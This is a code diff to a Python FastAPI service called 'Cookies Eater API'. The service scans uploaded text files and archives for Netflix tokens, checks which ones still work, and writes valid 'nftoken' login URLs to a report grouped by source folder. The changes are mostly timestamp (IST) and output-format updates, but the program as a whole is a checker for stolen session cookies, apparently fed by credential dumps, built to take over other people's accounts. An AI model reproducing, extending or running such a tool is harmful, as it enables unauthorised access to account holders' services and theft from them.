@@ -11,7 +11,7 @@ import uuid
 import zipfile
 from collections import Counter
 from concurrent.futures import ThreadPoolExecutor, as_completed
-from datetime import datetime, timezone
+from datetime import datetime, timezone, timedelta
 from pathlib import Path
 from typing import Optional, List
 
@@ -30,6 +30,7 @@ ARCHIVE_EXTENSIONS = (
 
 DEFAULT_WORKERS = 15
 MAX_WORKERS = 20
+IST = timezone(timedelta(hours=5, minutes=30))
 
 
 class UpstashStore:
@@ -146,6 +147,8 @@ class NetflixTokenScanner:
         self.valid_cb = valid_cb
         self.output_dir = output_dir or "."
         self.input_label = input_label
+        self.run_time_ist_str = ""
+        self.run_id_str = ""
 
         self.output_lock = threading.Lock()
         self.output_file = None
@@ -168,18 +171,13 @@ class NetflixTokenScanner:
         return self.thread_local.session
 
     def _init_output_file(self):
-        run_id = datetime.now(timezone.utc).strftime("%Y%m%d_%H%M%S")
-        filename = f"valid_netflix_tokens_{run_id}.txt"
+        now_ist = datetime.now(IST)
+        self.run_id_str = now_ist.strftime("%Y%m%d_%H%M%S")
+        self.run_time_ist_str = now_ist.strftime("%d %b %Y, %I:%M:%S %p (IST)")
+        filename = f"valid_netflix_tokens_{self.run_id_str}.txt"
         self.output_path = os.path.join(self.output_dir, filename)
         self.output_file = open(self.output_path, "w", encoding="utf-8")
-
-        now_utc = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
-        self.output_file.write("============================================================\n")
-        self.output_file.write("                 COOKIES EATER — NETFLIX URLS\n")
-        self.output_file.write("============================================================\n")
-        self.output_file.write(f"Run Time : {now_utc}\n")
-        self.output_file.write(f"Input    : {self.input_label}\n")
-        self.output_file.write("============================================================\n\n")
+        self.output_file.write(f"COOKIES EATER — Scanning started at {self.run_time_ist_str}\n")
         self.output_file.flush()
         self._log(f"[INFO] Live output file: {filename}")
 
@@ -187,9 +185,9 @@ class NetflixTokenScanner:
         with self.output_lock:
             idx = len(self.valid_results) + 1
             self.valid_results.append(result)
-            self.output_file.write(f"{idx}. URL:\n")
-            self.output_file.write(f"   {result['url']}\n")
-            self.output_file.write(f"   Source: {result['source_detail']}\n\n")
+            self.output_file.write(f"[{idx}]\n")
+            self.output_file.write(f"URL    : {result['url']}\n")
+            self.output_file.write(f"Source : {result['relative_path']}\n\n")
             self.output_file.flush()
         if self.valid_cb:
             try:
@@ -200,12 +198,54 @@ class NetflixTokenScanner:
     def _close_output_file(self):
         with self.output_lock:
             if self.output_file:
-                self.output_file.write("============================================================\n")
-                self.output_file.write(f"Total Valid URLs : {len(self.valid_results)}\n")
-                self.output_file.write(f"Total Invalid    : {len(self.failed_results)}\n")
-                self.output_file.write("============================================================\n")
                 self.output_file.close()
                 self.output_file = None
+
+        # Rewrite final output cleanly with IST timestamp and per-folder counts
+        if self.output_path and os.path.exists(self.output_path):
+            group_counts = Counter(r["folder_group"] for r in self.valid_results)
+            sorted_groups = sorted(
+                group_counts.items(),
+                key=lambda kv: (self._folder_priority(kv[0]), kv[0].lower()),
+            )
+
+            sep = "=" * 60
+            sub = "-" * 60
+            lines = []
+            lines.append(sep)
+            lines.append("                 COOKIES EATER — NETFLIX VALID URLS")
+            lines.append(sep)
+            lines.append(f"Run Date & Time : {self.run_time_ist_str}")
+            lines.append(f"Input Source    : {self.input_label}")
+            lines.append(f"Total Valid URLs: {len(self.valid_results)}")
+            if sorted_groups:
+                lines.append(sub)
+                lines.append("VALID URLS BY FOLDER:")
+                for group_name, count in sorted_groups:
+                    lines.append(f"  {group_name:<26}: {count}")
+            lines.append(sep)
+            lines.append("")
+
+            if not self.valid_results:
+                lines.append("No valid URLs found in this run.")
+                lines.append("")
+            else:
+                for idx, res in enumerate(self.valid_results, 1):
+                    lines.append(f"[{idx}]")
+                    lines.append(f"URL    : {res['url']}")
+                    lines.append(f"Source : {res['relative_path']}")
+                    lines.append("")
+
+            lines.append(sep)
+            lines.append(f"Total Valid   : {len(self.valid_results)}")
+            lines.append(f"Total Invalid : {len(self.failed_results)}")
+            lines.append(sep)
+
+            try:
+                with open(self.output_path, "w", encoding="utf-8") as f:
+                    f.write("\n".join(lines) + "\n")
+            except Exception as e:
+                self._log(f"[WARN] Could not rewrite final output: {e}")
 
     def _folder_priority(self, folder_name):
         name = folder_name.lower()
@@ -232,6 +272,15 @@ class NetflixTokenScanner:
             if score < 5:
                 return score
         return 5
+
+    def _get_folder_group(self, relative_path):
+        parts = Path(relative_path).parts
+        for part in reversed(parts[:-1]):
+            if self._folder_priority(part) < 5:
+                return part.strip()
+        if len(parts) > 1:
+            return parts[0].strip()
+        return "Root"
 
     def _is_archive(self, path):
         lower = path.lower()
@@ -440,7 +489,7 @@ class NetflixTokenScanner:
         except Exception:
             return False
 
-    def process_file(self, file_path, source_label, relative_path, source_detail):
+    def process_file(self, file_path, source_label, relative_path):
         try:
             with open(file_path, "r", encoding="utf-8", errors="ignore") as f:
                 content = f.read()
@@ -461,19 +510,12 @@ class NetflixTokenScanner:
 
             is_valid = self.validate_token(token)
 
-            expiry_str = "Unknown"
-            if isinstance(expires, (int, float)):
-                try:
-                    expiry_str = datetime.fromtimestamp(expires, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
-                except Exception:
-                    expiry_str = str(expires)
-
+            folder_group = self._get_folder_group(relative_path)
             result = {
                 "url": f"https://netflix.com/?nftoken={token}",
                 "source": source_label,
                 "relative_path": relative_path,
-                "expiry": expiry_str,
-                "source_detail": source_detail,
+                "folder_group": folder_group,
             }
 
             if is_valid:
@@ -510,16 +552,11 @@ class NetflixTokenScanner:
                         return
                     txt_files = self.find_txt_files(temp_dir)
                     self._log(f"[INFO] Found {len(txt_files)} .txt file(s) inside archive")
-                    archive_name = os.path.basename(input_path)
-                    entries = []
-                    for f in txt_files:
-                        rel = os.path.relpath(f, temp_dir)
-                        entries.append((
-                            f,
-                            f"ARCHIVE: {archive_name}",
-                            rel,
-                            f"{rel} (inside {archive_name})",
-                        ))
+                    source_label = f"ARCHIVE: {os.path.basename(input_path)}"
+                    entries = [
+                        (f, source_label, os.path.relpath(f, temp_dir))
+                        for f in txt_files
+                    ]
                     self._process_entries(entries)
                 finally:
                     shutil.rmtree(temp_dir, ignore_errors=True)
@@ -529,22 +566,18 @@ class NetflixTokenScanner:
                 self._log(f"\n=== DIRECTORY: {folder_title} ===")
                 txt_files = self.find_txt_files(input_path)
                 self._log(f"[INFO] Found {len(txt_files)} .txt file(s)")
-                entries = []
-                for f in txt_files:
-                    rel = os.path.relpath(f, input_path)
-                    entries.append((
-                        f,
-                        f"DIR: {folder_title}",
-                        rel,
-                        rel,
-                    ))
+                source_label = f"DIR: {folder_title}"
+                entries = [
+                    (f, source_label, os.path.relpath(f, input_path))
+                    for f in txt_files
+                ]
                 self._process_entries(entries)
 
             elif os.path.isfile(input_path):
                 fname = os.path.basename(input_path)
                 self._log(f"\n=== FILE: {fname} ===")
                 self._process_entries([
-                    (input_path, "FILE", fname, fname)
+                    (input_path, "FILE", fname)
                 ])
 
             else:
@@ -584,7 +617,7 @@ class NetflixTokenScanner:
             self._log("\nNo new valid tokens found in this run.")
 
 
-app = FastAPI(title="Cookies Eater API", version="1.2.0")
+app = FastAPI(title="Cookies Eater API", version="1.3.0")
 
 app.add_middleware(
     CORSMiddleware,
@@ -634,7 +667,7 @@ def _run_scan_job(job_id: str, work_dir: str, input_path: str, workers: int, run
         with JOBS_LOCK:
             logs = job["logs"]
             logs.append({
-                "t": datetime.now().strftime("%H:%M:%S"),
+                "t": datetime.now(IST).strftime("%I:%M:%S %p"),
                 "msg": msg,
             })
             if len(logs) > MAX_LOGS_PER_JOB:
@@ -654,7 +687,7 @@ def _run_scan_job(job_id: str, work_dir: str, input_path: str, workers: int, run
     try:
         with JOBS_LOCK:
             job["status"] = "running"
-            job["started_at"] = datetime.now(timezone.utc).isoformat()
+            job["started_at"] = datetime.now(IST).isoformat()
 
         log_cb("[INFO] Scanner started...")
 
@@ -679,7 +712,7 @@ def _run_scan_job(job_id: str, work_dir: str, input_path: str, workers: int, run
 
         with JOBS_LOCK:
             job["status"] = "completed"
-            job["finished_at"] = datetime.now(timezone.utc).isoformat()
+            job["finished_at"] = datetime.now(IST).isoformat()
             job["valid_results"] = scanner.valid_results
             job["stats"] = {
                 "valid": len(scanner.valid_results),
@@ -704,7 +737,7 @@ def _run_scan_job(job_id: str, work_dir: str, input_path: str, workers: int, run
         with JOBS_LOCK:
             job["status"] = "failed"
             job["error"] = str(e)
-            job["finished_at"] = datetime.now(timezone.utc).isoformat()
+            job["finished_at"] = datetime.now(IST).isoformat()
         log_cb(f"[ERROR] Job failed: {e}")
     finally:
         try:
@@ -716,10 +749,7 @@ def _run_scan_job(job_id: str, work_dir: str, input_path: str, workers: int, run
 
 @app.get("/")
 def root():
-    return {
-        "service": "Cookies Eater API",
-        "status": "ok",
-    }
+    return {"service": "Cookies Eater API", "status": "ok"}
 
 
 @app.get("/api/health")
@@ -729,7 +759,7 @@ def health():
         "status": "ok",
         "upstash_connected": UPSTASH.enabled,
         "active_jobs": active_jobs,
-        "time": datetime.now(timezone.utc).isoformat(),
+        "time": datetime.now(IST).isoformat(),
     }
 
 
@@ -798,8 +828,15 @@ async def start_scan(
                 input_path = txt_files[0]
                 label = os.path.basename(txt_files[0])
             else:
+                # Use top-level folder names for clean label if multiple folders were uploaded
+                top_entries = sorted(os.listdir(uploads_dir))
+                if len(top_entries) == 1 and os.path.isdir(os.path.join(uploads_dir, top_entries[0])):
+                    label = top_entries[0]
+                elif len(top_entries) <= 3:
+                    label = ", ".join(top_entries)
+                else:
+                    label = f"Folder / Multiple Upload ({len(txt_files)} files)"
                 input_path = uploads_dir
-                label = "Folder / Multiple Files"
 
     except HTTPException:
         shutil.rmtree(work_dir, ignore_errors=True)
@@ -812,7 +849,7 @@ async def start_scan(
     job = {
         "job_id": job_id,
         "status": "queued",
-        "created_at": datetime.now(timezone.utc).isoformat(),
+        "created_at": datetime.now(IST).isoformat(),
         "started_at": None,
         "finished_at": None,
         "input_label": label,
